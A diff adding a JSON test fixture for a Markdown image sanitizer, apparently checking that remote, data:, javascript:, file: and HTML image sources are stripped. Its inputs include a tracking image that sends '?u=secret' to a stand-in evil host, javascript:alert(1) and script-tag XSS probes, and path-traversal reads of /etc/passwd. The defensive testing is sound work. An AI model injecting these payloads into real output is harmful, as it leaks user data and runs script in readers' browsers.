@@ -1,0 +1,195 @@
+[
+  {
+    "id": "img-remote",
+    "category": "remote-image",
+    "md": "![x](http://evil/x.png)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-tracker",
+    "category": "remote-image",
+    "md": "![](https://evil.example/p.gif?u=secret)",
+    "mustContainText": [
+      "p.gif"
+    ]
+  },
+  {
+    "id": "img-title",
+    "category": "remote-image",
+    "md": "![x](http://evil/x.png \"título\")",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-data-svg",
+    "category": "data-image",
+    "md": "![x](data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=)",
+    "mustContainText": [
+      "x"
+    ],
+    "mustNotInAttributes": [
+      "data:"
+    ]
+  },
+  {
+    "id": "img-js",
+    "category": "js-image",
+    "md": "![x](javascript:alert(1))",
+    "mustContainText": [
+      "x"
+    ],
+    "mustNotInAttributes": [
+      "javascript:"
+    ]
+  },
+  {
+    "id": "img-blob",
+    "category": "js-image",
+    "md": "![x](blob:https://evil.example/uuid)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-file-url",
+    "category": "file-image",
+    "md": "![x](file:///etc/passwd)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-relative",
+    "category": "local-image",
+    "md": "![x](/api/file?path=../../etc/passwd)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-local-space",
+    "category": "local-image",
+    "md": "![x](/home/me/a b.png)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-windows",
+    "category": "local-image",
+    "md": "![x](C:\\Users\\me\\a.png)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-ref",
+    "category": "image-reference",
+    "md": "![x][r]\n\n[r]: http://evil/x.png",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-ref-data",
+    "category": "image-reference",
+    "md": "![r][]\n\n[r]: data:image/png;base64,AAAA",
+    "mustContainText": [
+      "[r][]"
+    ],
+    "mustNotInAttributes": [
+      "data:image/png"
+    ]
+  },
+  {
+    "id": "img-in-link",
+    "category": "image-in-link",
+    "md": "[![x](http://evil/x.png)](https://ok.example/)",
+    "mustContainText": [
+      "x",
+      "ok.example"
+    ]
+  },
+  {
+    "id": "img-alt-html",
+    "category": "image-alt-html",
+    "md": "![<script>alert(1)</script>](http://evil/x.png)",
+    "mustContainText": [
+      "script"
+    ]
+  },
+  {
+    "id": "img-angle-dest",
+    "category": "image-destination",
+    "md": "![x](<http://evil/x y.png>)",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-table-cell",
+    "category": "image-table",
+    "md": "| imagem |\n| - |\n| ![x](http://evil/x.png) |",
+    "mustContainText": [
+      "imagem"
+    ]
+  },
+  {
+    "id": "img-footnote",
+    "category": "image-footnote",
+    "md": "texto[^1]\n\n[^1]: ![x](http://evil/x.png)",
+    "mustContainText": [
+      "texto"
+    ]
+  },
+  {
+    "id": "img-emphasis",
+    "category": "image-emphasis",
+    "md": "**![x](http://evil/x.png)**",
+    "mustContainText": [
+      "x"
+    ]
+  },
+  {
+    "id": "img-html-img",
+    "category": "html-image",
+    "md": "<img src=\"http://evil/x.png\">",
+    "mustContainText": [
+      "src="
+    ],
+    "mustNotInAttributes": [
+      "http://evil/x.png"
+    ]
+  },
+  {
+    "id": "img-svg-image",
+    "category": "html-image",
+    "md": "<svg><image href=\"http://evil/x.png\"/></svg>",
+    "mustContainText": [
+      "http://evil/x.png"
+    ]
+  },
+  {
+    "id": "img-picture-source",
+    "category": "html-image",
+    "md": "<picture><source srcset=\"http://evil/x.png\"></picture>",
+    "mustNotInAttributes": [
+      "srcset"
+    ]
+  },
+  {
+    "id": "img-control-code-inline",
+    "category": "control",
+    "unchanged": true,
+    "md": "imagem: `![x](http://evil/x.png)`"
+  },
+  {
+    "id": "img-control-fence-tilde",
+    "category": "control",
+    "unchanged": true,
+    "md": "~~~\n![x](http://evil/x.png)\n~~~"
+  }
+]
